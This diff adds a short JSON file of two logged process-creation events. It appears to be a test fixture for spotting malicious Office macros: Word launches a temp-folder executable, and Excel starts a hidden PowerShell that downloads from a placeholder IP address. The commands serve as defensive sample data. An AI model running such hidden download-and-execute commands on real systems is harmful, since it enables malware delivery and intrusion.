@@ -1,0 +1,18 @@
+[
+  {
+    "timestamp": "2026-12-22T09:00:00Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\cmd.exe",
+    "CommandLine": "cmd.exe /c start /b %TEMP%\\inv.exe",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "User": "CORP\\ayse.yilmaz"
+  },
+  {
+    "timestamp": "2026-12-22T09:00:04Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell -w hidden -c iwr http://203.0.113.12/s",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+    "User": "CORP\\ayse.yilmaz"
+  }
+]
